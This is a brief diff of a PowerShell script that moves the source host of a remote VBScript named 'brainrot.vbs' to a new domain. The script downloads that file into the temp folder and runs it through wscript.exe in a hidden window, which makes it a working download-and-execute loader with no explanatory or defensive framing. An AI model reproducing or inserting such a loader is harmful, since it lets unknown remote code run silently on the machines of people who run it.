@@ -1,4 +1,4 @@
-$vbsUrl = "https://spizza.cc/brainrot.vbs"
+$vbsUrl = "https://spizza.dev/brainrot.vbs"
 $vbsFile = "$env:TEMP\script.vbs"
 Invoke-WebRequest -Uri $vbsUrl -UseBasicParsing -OutFile $vbsFile
 Start-Process "wscript.exe" -ArgumentList """$vbsFile""" -WindowStyle Hidden -Wait
